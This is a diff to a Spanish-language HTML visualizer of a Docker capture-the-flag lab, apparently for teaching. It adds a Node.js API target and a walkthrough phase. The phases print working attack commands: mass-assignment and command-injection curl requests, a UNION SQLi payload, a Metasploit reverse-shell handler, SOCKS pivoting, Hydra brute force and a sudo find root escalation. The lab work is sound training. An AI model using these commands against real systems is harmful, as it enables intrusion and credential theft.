@@ -25,6 +25,7 @@
         .neon-border-red    { box-shadow: 0 0 15px rgba(255,0,0,0.4), inset 0 0 15px rgba(255,0,0,0.2); border-color: #ff0000; }
         .neon-border-cyan   { box-shadow: 0 0 15px rgba(0,255,255,0.4), inset 0 0 15px rgba(0,255,255,0.2); border-color: #00ffff; }
         .neon-border-yellow { box-shadow: 0 0 15px rgba(255,200,0,0.5), inset 0 0 15px rgba(255,200,0,0.2); border-color: #ffc800; }
+        .neon-border-purple { box-shadow: 0 0 15px rgba(180,0,255,0.4), inset 0 0 15px rgba(180,0,255,0.2); border-color: #b400ff; }
 
         ::-webkit-scrollbar { width: 8px; }
         ::-webkit-scrollbar-track { background: #111; }
@@ -137,7 +138,7 @@
             <!-- Flag Counter -->
             <div class="flex items-center gap-2 border border-yellow-700 rounded px-2 py-1 bg-yellow-900/20">
                 <i data-lucide="flag" class="w-3 h-3 text-yellow-400"></i>
-                <span id="flag-counter" class="text-yellow-400 font-bold text-[11px]">FLAGS: 0 / 8</span>
+                <span id="flag-counter" class="text-yellow-400 font-bold text-[11px]">FLAGS: 0 / 9</span>
             </div>
         </div>
     </header>
@@ -154,7 +155,7 @@
         <div id="topology-container" class="w-full md:w-2/3 h-1/2 md:h-full relative grid-bg p-4 flex flex-col justify-center flex-shrink-0">
 
             <!-- Network backgrounds -->
-            <div class="absolute left-[18%] top-[10%] bottom-[10%] w-[36%] border border-green-900/50 bg-green-900/10 rounded-lg pointer-events-none z-0">
+            <div class="absolute left-[18%] top-[5%] bottom-[5%] w-[36%] border border-green-900/50 bg-green-900/10 rounded-lg pointer-events-none z-0">
                 <span class="absolute -top-3 left-4 bg-[#050505] px-2 text-[10px] text-green-600 font-bold">RED DMZ (10.50.10.0/24)</span>
             </div>
             <div class="absolute right-[4%] top-[5%] bottom-[5%] w-[36%] border border-blue-900/50 bg-blue-900/10 rounded-lg pointer-events-none z-0">
@@ -187,30 +188,62 @@
                     </div>
                 </div>
 
-                <!-- Web / Pivot -->
-                <div id="node-web" class="node group cursor-help flex flex-col items-center w-28 relative left-[-1rem]">
-                    <div class="compromised-badge">ROOTED</div>
-                    <div class="w-14 h-14 rounded-lg bg-gray-900 border-2 border-gray-700 flex items-center justify-center relative">
-                        <i data-lucide="globe" class="text-gray-300 w-7 h-7"></i>
-                        <div class="radar-pulse"></div>
-                    </div>
-                    <div class="mt-2 text-center bg-gray-900/80 p-1 rounded text-[10px]">
-                        <p class="font-bold text-xs text-white">DVWA Web</p>
-                        <p class="text-green-500">10.50.10.10</p>
-                        <p class="text-blue-400 border-t border-gray-700 mt-1 pt-1">10.50.20.10</p>
-                        <p class="text-[9px] text-yellow-500 mt-0.5">Dual-Homed · Pivot</p>
+                <!-- DMZ Nodes: DVWA + API REST (columna centrada) -->
+                <div class="flex flex-col items-center gap-5 relative left-[-1rem]">
+
+                    <!-- Web / Pivot -->
+                    <div id="node-web" class="node group cursor-help flex flex-col items-center w-28">
+                        <div class="compromised-badge">ROOTED</div>
+                        <div class="w-14 h-14 rounded-lg bg-gray-900 border-2 border-gray-700 flex items-center justify-center relative">
+                            <i data-lucide="globe" class="text-gray-300 w-7 h-7"></i>
+                            <div class="radar-pulse"></div>
+                        </div>
+                        <div class="mt-2 text-center bg-gray-900/80 p-1 rounded text-[10px]">
+                            <p class="font-bold text-xs text-white">DVWA Web</p>
+                            <p class="text-green-500">10.50.10.10</p>
+                            <p class="text-blue-400 border-t border-gray-700 mt-1 pt-1">10.50.20.10</p>
+                            <p class="text-[9px] text-yellow-500 mt-0.5">Dual-Homed · Pivot</p>
+                        </div>
+
+                        <!-- Tooltip -->
+                        <div class="absolute top-full left-1/2 -translate-x-1/2 mt-2 w-60 bg-black/95 border border-green-700/60 rounded-md p-2 text-left text-[9px] leading-relaxed text-gray-300 opacity-0 invisible group-hover:opacity-100 group-hover:visible transition-all duration-200 z-50 pointer-events-none shadow-[0_0_12px_rgba(0,255,0,0.25)]">
+                            <p class="text-green-400 font-bold text-[10px] mb-1 border-b border-green-900 pb-1">empresa-web-publica</p>
+                            <p><span class="text-gray-500">IPs:</span> 10.50.10.10 (DMZ) / 10.50.20.10 (Corp)</p>
+                            <p><span class="text-gray-500">Servicio:</span> Apache 2.4.38 + DVWA (PHP)</p>
+                            <p class="mt-1 text-yellow-400">⚡ Dual-homed — punto de pivote principal</p>
+                            <p class="mt-1"><span class="text-gray-500">Vulns:</span> SQLi, File Upload sin validar, flag_enum.txt expuesto</p>
+                            <p><span class="text-gray-500">Creds DVWA:</span> admin / password</p>
+                        </div>
                     </div>
 
-                    <!-- Tooltip -->
-                    <div class="absolute top-full left-1/2 -translate-x-1/2 mt-2 w-60 bg-black/95 border border-green-700/60 rounded-md p-2 text-left text-[9px] leading-relaxed text-gray-300 opacity-0 invisible group-hover:opacity-100 group-hover:visible transition-all duration-200 z-50 pointer-events-none shadow-[0_0_12px_rgba(0,255,0,0.25)]">
-                        <p class="text-green-400 font-bold text-[10px] mb-1 border-b border-green-900 pb-1">empresa-web-publica</p>
-                        <p><span class="text-gray-500">IPs:</span> 10.50.10.10 (DMZ) / 10.50.20.10 (Corp)</p>
-                        <p><span class="text-gray-500">Servicio:</span> Apache 2.4.38 + DVWA (PHP)</p>
-                        <p class="mt-1 text-yellow-400">⚡ Único host dual-homed — punto de pivote</p>
-                        <p class="mt-1"><span class="text-gray-500">Vulns:</span> SQLi, File Upload sin validar, flag_enum.txt expuesto</p>
-                        <p><span class="text-gray-500">Creds DVWA:</span> admin / password</p>
+                    <!-- API REST Node.js — Dual-Homed -->
+                    <div id="node-api" class="node group cursor-help flex flex-col items-center w-28">
+                        <div class="compromised-badge">ROOTED</div>
+                        <div class="w-14 h-14 rounded-lg bg-gray-900 border-2 border-gray-700 flex items-center justify-center relative">
+                            <i data-lucide="code-2" class="text-gray-300 w-7 h-7"></i>
+                            <div class="radar-pulse"></div>
+                        </div>
+                        <div class="mt-2 text-center bg-gray-900/80 p-1 rounded text-[10px]">
+                            <p class="font-bold text-xs text-white">API REST</p>
+                            <p class="text-green-500">10.50.10.20</p>
+                            <p class="text-blue-400 border-t border-gray-700 mt-1 pt-1">10.50.20.15</p>
+                            <p class="text-[9px] text-yellow-500 mt-0.5">Node.js · Dual-Homed</p>
+                        </div>
+
+                        <!-- Tooltip -->
+                        <div class="absolute top-full left-1/2 -translate-x-1/2 mt-2 w-64 bg-black/95 border border-green-700/60 rounded-md p-2 text-left text-[9px] leading-relaxed text-gray-300 opacity-0 invisible group-hover:opacity-100 group-hover:visible transition-all duration-200 z-50 pointer-events-none shadow-[0_0_12px_rgba(0,255,0,0.25)]">
+                            <p class="text-green-400 font-bold text-[10px] mb-1 border-b border-green-900 pb-1">empresa-api-rest</p>
+                            <p><span class="text-gray-500">IPs:</span> 10.50.10.20 (DMZ) / 10.50.20.15 (Corp)</p>
+                            <p><span class="text-gray-500">Servicio:</span> Node.js 20 + Express 4 (ESM)</p>
+                            <p><span class="text-gray-500">Puerto:</span> 3000 (host: 3001)</p>
+                            <p class="mt-1 text-yellow-400">⚡ Dual-homed — segundo punto de pivote</p>
+                            <p class="mt-1"><span class="text-gray-500">Vulns:</span> Mass Assignment, SQLi, IDOR, Command Injection</p>
+                            <p><span class="text-gray-500">Creds API:</span> api_admin / password</p>
+                            <p class="mt-1 text-gray-500">Conecta a MySQL interno (10.50.20.20)</p>
+                        </div>
                     </div>
-                </div>
+
+                </div><!-- /DMZ Nodes -->
 
                 <!-- Red Interna (2x2 grid) -->
                 <div class="flex flex-col gap-6 w-44 relative right-2">
@@ -299,7 +332,7 @@
                                 <p><span class="text-gray-500">IP:</span> 10.50.20.20 (red-corporativa)</p>
                                 <p><span class="text-gray-500">Servicio:</span> MySQL 5.7</p>
                                 <p class="mt-1"><span class="text-gray-500">DB:</span> cft_valparaiso</p>
-                                <p class="text-gray-400">Tablas: empleados, nominas, logs_acceso, usuarios_sistema</p>
+                                <p class="text-gray-400">Tablas: empleados, nominas, logs_acceso, usuarios_sistema, api_usuarios</p>
                                 <p class="mt-1 text-red-400">⚠ Creds: root / root_compromised_pass</p>
                                 <p class="text-gray-400">(filtradas vía SSH y SMB)</p>
                             </div>
@@ -369,21 +402,22 @@
             {
                 title: "Fase 0: Preparación",
                 badge: "setup",
-                desc: "Entorno Docker inicializado. 6 contenedores corriendo: Kali en la DMZ, servidor web dual-homed (pivot), y 4 servicios en la red corporativa interna.",
+                desc: "Entorno Docker inicializado. 7 contenedores corriendo: Kali en la DMZ, DVWA y API REST dual-homed (2 pivotes), y 4 servicios en la red corporativa interna.",
                 cmd: "docker compose ps",
-                output: "NAME                  IMAGE                  STATUS\nempresa-web-publica   vulnerables/web-dvwa   running\nempresa-db-interna    mysql:5.7              running\nempresa-ftp-legado    fauria/vsftpd          running\nempresa-ssh-admin     custom-ubuntu          running\nempresa-smb-archivos  custom-ubuntu+samba    running\nkali-auditor          kali-rolling           running\n\n$ ip addr show eth0 | grep inet\n    inet 10.50.10.99/24 brd 10.50.10.255",
+                output: "NAME                  IMAGE                  STATUS\nempresa-web-publica   vulnerables/web-dvwa   running\nempresa-api-rest      node:20-alpine         running\nempresa-db-interna    mysql:5.7              running\nempresa-ftp-legado    fauria/vsftpd          running\nempresa-ssh-admin     custom-ubuntu          running\nempresa-smb-archivos  custom-ubuntu+samba    running\nkali-auditor          kali-rolling           running\n\n$ ip addr show eth0 | grep inet\n    inet 10.50.10.99/24 brd 10.50.10.255",
                 flags: 0, newFlags: [],
                 actions: []
             },
             {
                 title: "Fase 1: Reconocimiento DMZ",
                 badge: "recon",
-                desc: "nmap revela Apache con DVWA en 10.50.10.10. Gobuster con extensión .txt descubre flag_enum.txt expuesto sin autenticación — primer hallazgo.",
-                cmd: "nmap -sV -sC -T4 10.50.10.10\ngobuster dir -u http://10.50.10.10 -w /usr/share/wordlists/dirb/common.txt -x php,txt -t 30",
-                output: "PORT   STATE SERVICE  VERSION\n80/tcp open  http     Apache httpd 2.4.38 ((Debian))\n|_http-title: Damn Vulnerable Web Application (DVWA)\n|_http-server-header: Apache/2.4.38 (Debian)\n\n[gobuster]\n/index.php            (Status: 302)\n/config               (Status: 301)\n/hackable             (Status: 301)\n/flag_enum.txt        (Status: 200) [Size: 396]\n\n$ curl http://10.50.10.10/flag_enum.txt\nFLAG{F1_ENUM_G0BUST3R_CFT2026}",
+                desc: "nmap descubre dos hosts en la DMZ: DVWA (10.50.10.10:80) y una API REST Node.js (10.50.10.20:3000). Gobuster encuentra flag_enum.txt expuesto sin autenticación — primer hallazgo.",
+                cmd: "# Descubrimiento de hosts en la DMZ\nnmap -sn 10.50.10.0/24\n\n# Escaneo de servicios en ambos hosts\nnmap -sV -sC -T4 10.50.10.10 10.50.10.20\n\n# Fuzzing de directorios en DVWA\ngobuster dir -u http://10.50.10.10 -w /usr/share/wordlists/dirb/common.txt -x php,txt -t 30",
+                output: "# Hosts activos en la DMZ\n10.50.10.10  empresa-web-publica\n10.50.10.20  empresa-api-rest\n10.50.10.99  kali-auditor\n\n# DVWA (10.50.10.10)\nPORT   STATE SERVICE  VERSION\n80/tcp open  http     Apache httpd 2.4.38 ((Debian))\n|_http-title: Damn Vulnerable Web Application (DVWA)\n\n# API REST Node.js (10.50.10.20)\nPORT     STATE SERVICE VERSION\n3000/tcp open  http    Node.js Express\n| http-headers:\n|   X-Powered-By: Node.js/Express empresa-api v1.0\n\n# Gobuster DVWA\n/flag_enum.txt   (Status: 200) [Size: 396]\n\n$ curl http://10.50.10.10/flag_enum.txt\nFLAG{F1_ENUM_G0BUST3R_CFT2026}",
                 flags: 1, newFlags: ["F1: ENUM"],
                 actions: [
-                    { type: 'scan', from: 'kali', to: 'web', style: 'scanning' }
+                    { type: 'scan', from: 'kali', to: 'web', style: 'scanning' },
+                    { type: 'scan', from: 'kali', to: 'api', style: 'scanning' }
                 ]
             },
             {
@@ -394,17 +428,29 @@
                 output: "[sqlmap] Dumping table users...\nuser    | password\n--------+----------------------------------\nadmin   | 5f4dcc3b5aa765d61d8327deb882cf99  (password)\ngordonb | e99a18c428cb38d5f260853678922e03  (abc123)\n\n[msfvenom] Payload size: 1111 bytes. Saved as: shell.php\n[DVWA] File successfully uploaded to: hackable/uploads/shell.php\n\nFLAG{F2_RCE_W3BSHELL_CFT2026}",
                 flags: 2, newFlags: ["F2: RCE"],
                 actions: [
-                    { type: 'exploit', from: 'kali', to: 'web', style: 'exploiting' },
+                    { type: 'exploit',    from: 'kali', to: 'web', style: 'exploiting' },
                     { type: 'compromise', target: 'web', class: 'neon-border-red' }
+                ]
+            },
+            {
+                title: "Fase 2b: API REST — Mass Assignment + Command Injection",
+                badge: "api-exploit",
+                desc: "La API expone su índice de endpoints sin autenticación. Mass Assignment permite registrarse con role:\"admin\". El endpoint /api/admin/ping concatena el parámetro host directamente en exec() — Command Injection directo al flag.",
+                cmd: "# La API expone su índice sin autenticación\ncurl http://10.50.10.20:3000/\n\n# 1. Mass Assignment: crear usuario con rol admin\ncurl -sX POST http://10.50.10.20:3000/api/auth/register \\\n  -H 'Content-Type: application/json' \\\n  -d '{\"username\":\"hacker\",\"password\":\"pass\",\"role\":\"admin\"}'\n\n# 2. Login → obtener JWT (secret débil: \"secret\")\nTOKEN=$(curl -sX POST http://10.50.10.20:3000/api/auth/login \\\n  -H 'Content-Type: application/json' \\\n  -d '{\"username\":\"hacker\",\"password\":\"pass\"}' \\\n  | grep -o '\"token\":\"[^\"]*\"' | cut -d'\"' -f4)\n\n# 3. Command Injection → FLAG\ncurl -H \"Authorization: Bearer $TOKEN\" \\\n  \"http://10.50.10.20:3000/api/admin/ping?host=;cat+/flag_api.txt\"\n\n# Bonus: SQLi en /api/employees/search\ncurl -H \"Authorization: Bearer $TOKEN\" \\\n  \"http://10.50.10.20:3000/api/employees/search?q=%' UNION SELECT 1,username,password,role,activo,email FROM api_usuarios-- -\"",
+                output: "# Índice de endpoints (sin autenticación)\n{\"servicio\":\"CFT Valparaíso — API REST Empresarial\",\n \"endpoints\":[\"POST /api/auth/login\",\"POST /api/auth/register\",\n   \"GET /api/employees/search?q=\",\"GET /api/admin/ping?host=\",...]}\n\n# Mass Assignment\n{\"message\":\"Usuario creado\",\"username\":\"hacker\",\"role\":\"admin\"}\n\n# JWT obtenido (secret débil — crackeable con jwt.io / hashcat)\n{\"token\":\"eyJhbGciOiJIUzI1NiJ9...\",\"role\":\"admin\"}\n\n# Command Injection → FLAG\n{\"host\":\";cat /flag_api.txt\",\n \"output\":\"FLAG{F6_API_N0D3_CMD_1NJ3CT10N_CFT2026}\"}\n\n# SQLi (bonus) → vuelca api_usuarios con passwords en texto plano\n[{\"username\":\"api_admin\",\"password\":\"password\",\"role\":\"admin\"},\n {\"username\":\"jperez\",  \"password\":\"user1pass\",\"role\":\"user\"},\n {\"username\":\"mgarcia\", \"password\":\"letmein\",  \"role\":\"user\"}]",
+                flags: 3, newFlags: ["F3: API CMDi"],
+                actions: [
+                    { type: 'exploit',    from: 'kali', to: 'api', style: 'exploiting' },
+                    { type: 'compromise', target: 'api', class: 'neon-border-red' }
                 ]
             },
             {
                 title: "Fase 3: Post-Explotación (Reverse Shell)",
                 badge: "post-exploit",
-                desc: "Metasploit recibe la conexión inversa desde DVWA. ipconfig confirma que el servidor es dual-homed: 10.50.10.10 (DMZ) y 10.50.20.10 (Red Interna). Punto de pivote confirmado.",
+                desc: "Metasploit recibe la conexión inversa desde DVWA. ifconfig confirma que el servidor es dual-homed: 10.50.10.10 (DMZ) y 10.50.20.10 (Red Interna). Punto de pivote principal confirmado.",
                 cmd: "msfconsole -q\nuse exploit/multi/handler\nset payload php/meterpreter/reverse_tcp\nset LHOST 10.50.10.99 ; set LPORT 4444\nrun",
-                output: "[*] Started reverse TCP handler on 10.50.10.99:4444\n[*] Sending stage (39282 bytes) to 10.50.10.10\n[*] Meterpreter session 1 opened\n\nmeterpreter > sysinfo\nComputer : empresa-web-publica\nOS       : Linux 5.10.0 (Debian)\n\nmeterpreter > ipconfig\neth0: 10.50.10.10/24  (DMZ)\neth1: 10.50.20.10/24  (RED CORPORATIVA)\n\n[+] Servidor dual-homed confirmado — punto de pivote activo",
-                flags: 2, newFlags: [],
+                output: "[*] Started reverse TCP handler on 10.50.10.99:4444\n[*] Sending stage (39282 bytes) to 10.50.10.10\n[*] Meterpreter session 1 opened\n\nmeterpreter > sysinfo\nComputer : empresa-web-publica\nOS       : Linux 5.10.0 (Debian)\n\nmeterpreter > ifconfig\neth0: 10.50.10.10/24  (DMZ)\neth1: 10.50.20.10/24  (RED CORPORATIVA)\n\n[+] Servidor dual-homed confirmado — punto de pivote activo",
+                flags: 3, newFlags: [],
                 actions: [
                     { type: 'scan', from: 'web', to: 'kali', style: 'exploiting' }
                 ]
@@ -415,7 +461,7 @@
                 desc: "Se configura autoroute hacia la red interna y un proxy SOCKS5. El servidor DVWA actúa como router oculto. Proxychains redirige todo el tráfico de Kali a través del pivot.",
                 cmd: "meterpreter > run post/multi/manage/autoroute SUBNET=10.50.20.0\nmeterpreter > background\n\nuse auxiliary/server/socks_proxy\nset SRVPORT 1080 ; set VERSION 5 ; set SRVHOST 127.0.0.1\nrun -j",
                 output: "[*] Adding route to 10.50.20.0/255.255.255.0 via session 1\n[+] Route added successfully\n\n[*] Auxiliary module running as background job 0.\n[*] Starting SOCKS5 proxy on 127.0.0.1:1080\n\n# Verificar pivoting:\nproxychains ping -c 2 10.50.20.20\n[proxychains] chain: 127.0.0.1:1080 -> 10.50.20.20\n64 bytes from 10.50.20.20: icmp_seq=1 ttl=64\n[+] Red interna ahora accesible desde Kali",
-                flags: 2, newFlags: [],
+                flags: 3, newFlags: [],
                 actions: [
                     { type: 'pivot', target: 'web', class: 'neon-border-cyan text-cyan-400' }
                 ]
@@ -423,16 +469,16 @@
             {
                 title: "Fase 4: Reconocimiento Red Interna",
                 badge: "recon",
-                desc: "Usando proxychains, nmap descubre 4 servicios en la red corporativa — hasta ahora inaccesibles desde Kali sin el pivote.",
+                desc: "Usando proxychains, nmap descubre 5 hosts en la red corporativa — incluyendo 10.50.20.15 (API REST dual-homed). Los 4 servicios internos eran inaccesibles sin el pivote.",
                 cmd: "proxychains nmap -sT -sV -Pn -T3 10.50.20.0/24",
-                output: "[proxychains] chain: 127.0.0.1:1080 -> 10.50.20.x\n\nHost: 10.50.20.20  Ports: 3306/open/tcp MySQL 5.7.44\nHost: 10.50.20.30  Ports: 21/open/tcp  vsftpd 3.0.3\nHost: 10.50.20.40  Ports: 22/open/tcp  OpenSSH 8.9p1 Ubuntu\nHost: 10.50.20.50  Ports: 445/open/tcp Samba smbd 4.x\n\n[+] 4 hosts descubiertos en red corporativa",
-                flags: 2, newFlags: [],
+                output: "[proxychains] chain: 127.0.0.1:1080 -> 10.50.20.x\n\nHost: 10.50.20.15  Ports: 3000/open/tcp Node.js Express (empresa-api-rest)\nHost: 10.50.20.20  Ports: 3306/open/tcp MySQL 5.7.44\nHost: 10.50.20.30  Ports: 21/open/tcp  vsftpd 3.0.3\nHost: 10.50.20.40  Ports: 22/open/tcp  OpenSSH 8.9p1 Ubuntu\nHost: 10.50.20.50  Ports: 445/open/tcp Samba smbd 4.x\n\n[+] 5 hosts descubiertos en red corporativa\n[!] 10.50.20.15 = API REST (ya comprometida desde DMZ — segundo pivote disponible)",
+                flags: 3, newFlags: [],
                 actions: [
                     { type: 'scan', from: 'kali', to: 'web', style: 'pivoting' },
-                    { type: 'scan', from: 'web', to: 'ftp', style: 'scanning' },
-                    { type: 'scan', from: 'web', to: 'ssh', style: 'scanning' },
-                    { type: 'scan', from: 'web', to: 'smb', style: 'scanning' },
-                    { type: 'scan', from: 'web', to: 'db',  style: 'scanning' }
+                    { type: 'scan', from: 'web',  to: 'ftp', style: 'scanning' },
+                    { type: 'scan', from: 'web',  to: 'ssh', style: 'scanning' },
+                    { type: 'scan', from: 'web',  to: 'smb', style: 'scanning' },
+                    { type: 'scan', from: 'web',  to: 'db',  style: 'scanning' }
                 ]
             },
             {
@@ -441,10 +487,10 @@
                 desc: "Hydra encuentra credenciales por defecto en vsftpd (msfadmin/msfadmin). El protocolo FTP transmite todo en texto plano. Se descarga FLAG.txt del servidor.",
                 cmd: "proxychains hydra -l msfadmin -P /usr/share/wordlists/rockyou.txt ftp://10.50.20.30 -t 4\n\nproxychains ftp 10.50.20.30\n# msfadmin / msfadmin\nftp> ls\nftp> get FLAG.txt",
                 output: "[21][ftp] host: 10.50.20.30  login: msfadmin  password: msfadmin\n\nConnected to 10.50.20.30.\n220 (vsFTPd 3.0.3)\nName: msfadmin\n331 Please specify the password.\n230 Login successful.\n\nftp> ls -la\n  FLAG.txt\n  reportes/\n\nftp> get FLAG.txt\nFLAG{F3_FTP_P1V0T_CR3D_CFT2026}",
-                flags: 3, newFlags: ["F3: FTP"],
+                flags: 4, newFlags: ["F4: FTP"],
                 actions: [
-                    { type: 'scan',      from: 'kali', to: 'web', style: 'pivoting' },
-                    { type: 'exploit',   from: 'web',  to: 'ftp', style: 'exploiting' },
+                    { type: 'scan',       from: 'kali', to: 'web', style: 'pivoting' },
+                    { type: 'exploit',    from: 'web',  to: 'ftp', style: 'exploiting' },
                     { type: 'compromise', target: 'ftp', class: 'neon-border-red' }
                 ]
             },
@@ -454,10 +500,10 @@
                 desc: "Hydra revela contraseñas débiles en admin y root. El .bash_history del administrador filtra credenciales de otros servicios internos — hallazgo crítico de OPSEC.",
                 cmd: "proxychains hydra -L usuarios_ssh.txt -P passwords_lab.txt ssh://10.50.20.40 -t 4\n\nproxychains ssh admin@10.50.20.40   # admin123\ncat /home/admin/.bash_history\ncat /home/admin/flag.txt",
                 output: "[22][ssh] host: 10.50.20.40  login: admin     password: admin123\n[22][ssh] host: 10.50.20.40  login: root      password: toor\n[22][ssh] host: 10.50.20.40  login: empleado  password: empleado2024\n\n$ cat /home/admin/.bash_history\nmysql -h 10.50.20.20 -u root -proot_compromised_pass cft_valparaiso\nsmbclient //10.50.20.50/confidencial -U empleado%empleado123\nftp 10.50.20.30\n\n$ cat /home/admin/flag.txt\nFLAG{F4_SSH_ADM1N_BRUT3_CFT2026}",
-                flags: 4, newFlags: ["F4: SSH admin"],
+                flags: 5, newFlags: ["F5: SSH admin"],
                 actions: [
-                    { type: 'scan',      from: 'kali', to: 'web', style: 'pivoting' },
-                    { type: 'exploit',   from: 'web',  to: 'ssh', style: 'exploiting' },
+                    { type: 'scan',       from: 'kali', to: 'web', style: 'pivoting' },
+                    { type: 'exploit',    from: 'web',  to: 'ssh', style: 'exploiting' },
                     { type: 'compromise', target: 'ssh', class: 'neon-border-red' }
                 ]
             },
@@ -467,7 +513,7 @@
                 desc: "Como 'empleado', sudo -l revela NOPASSWD en /usr/bin/find (misconfiguration). find -exec escala a root sin contraseña. También se detecta SUID en python3 (GTFOBins).",
                 cmd: "proxychains ssh empleado@10.50.20.40   # empleado2024\n\n# Reconocimiento de vectores\nsudo -l\nfind / -perm -4000 -type f 2>/dev/null\n\n# Vector 1: sudo misconfiguration\nsudo find . -exec /bin/sh \\; -quit\n\n# Verificar escalación\nid\ncat /root/flag.txt",
                 output: "$ sudo -l\n(root) NOPASSWD: /usr/bin/find\n\n$ find / -perm -4000 -type f 2>/dev/null\n/usr/bin/python3.10   <-- SUID (vector alternativo)\n/usr/bin/passwd\n/usr/bin/sudo\n\n$ sudo find . -exec /bin/sh \\; -quit\n\n# id\nuid=0(root) gid=0(root) groups=0(root)\n\n# cat /root/flag.txt\nFLAG{F4_SSH_R00T_PR1V_CFT2026}\n\n# cat /home/admin/scripts/conectar_db.sh\nmysql -h 10.50.20.20 -u root -proot_compromised_pass cft_valparaiso",
-                flags: 5, newFlags: ["F5: SSH root (privesc)"],
+                flags: 6, newFlags: ["F6: SSH root (privesc)"],
                 actions: [
                     { type: 'scan',    from: 'kali', to: 'web', style: 'pivoting' },
                     { type: 'privesc', from: 'web',  to: 'ssh', style: 'privesc' }
@@ -479,23 +525,23 @@
                 desc: "Share 'compartido' es accesible sin autenticación y expone el organigrama con IPs internas. Hydra crackea el share 'confidencial' (empleado/empleado123) y revela credenciales de toda la infraestructura.",
                 cmd: "# Share público (anónimo)\nproxychains smbclient //10.50.20.50/compartido -N\n> ls  ;  get organigrama_2025.txt  ;  get FLAG.txt\n\n# Fuerza bruta share confidencial\nproxychains hydra -l empleado -P passwords_lab.txt smb://10.50.20.50 -t 1\n\n# Share confidencial con credenciales\nproxychains smbclient //10.50.20.50/confidencial -U empleado%empleado123\n> get accesos_sistemas.txt  ;  get FLAG.txt",
                 output: "# SHARE COMPARTIDO (anónimo)\nAnonymous login successful\n  organigrama_2025.txt   -- emails, roles, IPs internas\n  contactos_ti.txt       -- IPs: DB=10.50.20.20, FTP=10.50.20.30\n  FLAG.txt\nFLAG{F5_SMB_PUB_AN0N1M0_CFT2026}\n\n# HYDRA SMB\n[445][smb] login: empleado  password: empleado123\n\n# SHARE CONFIDENCIAL\n  nomina_2025.txt        -- salarios y RUTs de empleados\n  accesos_sistemas.txt   -- DB: root/root_compromised_pass\n  contratos_2025.txt     -- contratos con proveedores\n  FLAG.txt\nFLAG{F5_SMB_C0NF1D_CR3D_CFT2026}",
-                flags: 7, newFlags: ["F6: SMB público", "F7: SMB confidencial"],
+                flags: 8, newFlags: ["F7: SMB público", "F8: SMB confidencial"],
                 actions: [
-                    { type: 'scan',      from: 'kali', to: 'web', style: 'pivoting' },
-                    { type: 'exploit',   from: 'web',  to: 'smb', style: 'exploiting' },
+                    { type: 'scan',       from: 'kali', to: 'web', style: 'pivoting' },
+                    { type: 'exploit',    from: 'web',  to: 'smb', style: 'exploiting' },
                     { type: 'compromise', target: 'smb', class: 'neon-border-red' }
                 ]
             },
             {
                 title: "Fase 5.5: MySQL — Exfiltración de Base de Datos",
                 badge: "exfil",
-                desc: "Con credenciales exfiltradas del share SMB, se accede a la DB corporativa. Se vuelcan 10 empleados, hashes MD5 crackeables con John, nóminas, logs de acceso y el flag final.",
-                cmd: "proxychains mariadb -h 10.50.20.20 -u root -proot_compromised_pass\n\nUSE cft_valparaiso;\nSHOW TABLES;\nSELECT usuario, password_hash, rol FROM usuarios_sistema;\nSELECT * FROM _flag_ctf;",
-                output: "Welcome to the MariaDB monitor.\n\nSHOW TABLES:\n  empleados\n  logs_acceso\n  nominas\n  usuarios_sistema\n  _flag_ctf\n\nSELECT usuario, password_hash, rol FROM usuarios_sistema:\n  admin      | 5f4dcc3b... (password)  | admin\n  sfuentes   | 21232f29... (admin)     | admin\n  fherrera   | d8578edf... (qwerty)    | usuario\n  mcontreras | 0d107d09... (letmein)   | usuario\n  backup_usr | e10adc39... (123456)    | auditor\n\nSELECT * FROM _flag_ctf:\nFLAG{F5_MYSQL_D4T4_3XF1L7R4T10N_CFT2026}\n\n[*] OBJETIVO COMPLETADO — RED INTERNA TOTALMENTE COMPROMETIDA",
-                flags: 8, newFlags: ["F8: MySQL DB"],
+                desc: "Con credenciales exfiltradas del share SMB, se accede a la DB corporativa. Se vuelcan empleados, hashes MD5, nóminas, tabla api_usuarios con passwords en texto plano, logs de auditoría y el flag final.",
+                cmd: "proxychains mariadb -h 10.50.20.20 -u root -proot_compromised_pass\n\nUSE cft_valparaiso;\nSHOW TABLES;\nSELECT usuario, password_hash, rol FROM usuarios_sistema;\nSELECT username, password, role FROM api_usuarios;\nSELECT * FROM _flag_ctf;",
+                output: "Welcome to the MariaDB monitor.\n\nSHOW TABLES:\n  empleados\n  logs_acceso\n  nominas\n  usuarios_sistema\n  api_usuarios        <-- tabla creada por API REST\n  _flag_api\n  _flag_ctf\n\nSELECT usuario, password_hash, rol FROM usuarios_sistema:\n  admin      | 5f4dcc3b... (password)  | admin\n  sfuentes   | 21232f29... (admin)     | admin\n  fherrera   | d8578edf... (qwerty)    | usuario\n\nSELECT username, password, role FROM api_usuarios:\n  api_admin | password  | admin    <-- texto plano!\n  jperez    | user1pass | user\n  mgarcia   | letmein   | user\n\nSELECT * FROM _flag_ctf:\nFLAG{F5_MYSQL_D4T4_3XF1L7R4T10N_CFT2026}\n\n[*] OBJETIVO COMPLETADO — 9/9 FLAGS — RED TOTALMENTE COMPROMETIDA",
+                flags: 9, newFlags: ["F9: MySQL DB"],
                 actions: [
-                    { type: 'scan',      from: 'kali', to: 'web', style: 'pivoting' },
-                    { type: 'exploit',   from: 'web',  to: 'db',  style: 'exploiting' },
+                    { type: 'scan',       from: 'kali', to: 'web', style: 'pivoting' },
+                    { type: 'exploit',    from: 'web',  to: 'db',  style: 'exploiting' },
                     { type: 'compromise', target: 'db', class: 'neon-border-red' }
                 ]
             }
@@ -536,8 +582,8 @@
 
             // Flag counter
             const total = step.flags;
-            document.getElementById('flag-counter').textContent = `FLAGS: ${total} / 8`;
-            if (total === 8) {
+            document.getElementById('flag-counter').textContent = `FLAGS: ${total} / 9`;
+            if (total === 9) {
                 document.getElementById('flag-counter').classList.add('neon-text-yellow');
             }
 
@@ -566,13 +612,12 @@
         }
 
         function resetNodes() {
-            ['kali','web','ftp','ssh','smb','db'].forEach(id => {
+            ['kali','web','api','ftp','ssh','smb','db'].forEach(id => {
                 const el = document.getElementById('node-' + id);
                 if (!el) return;
                 const inner = el.querySelector('div');
-                // Strip all neon border classes
                 inner.className = inner.className
-                    .replace(/neon-border-red|neon-border-cyan|neon-border-yellow|border-gray-700/g, 'border-gray-700');
+                    .replace(/neon-border-red|neon-border-cyan|neon-border-yellow|neon-border-purple|border-gray-700/g, 'border-gray-700');
                 el.classList.remove('compromised', 'privesced');
                 if (id === 'kali') {
                     inner.className = inner.className.replace('border-gray-700', 'neon-border-green');
@@ -592,7 +637,6 @@
                         drawLine(act.from, act.to, act.style);
                         document.getElementById('node-' + act.from).classList.add('is-scanning');
                     }
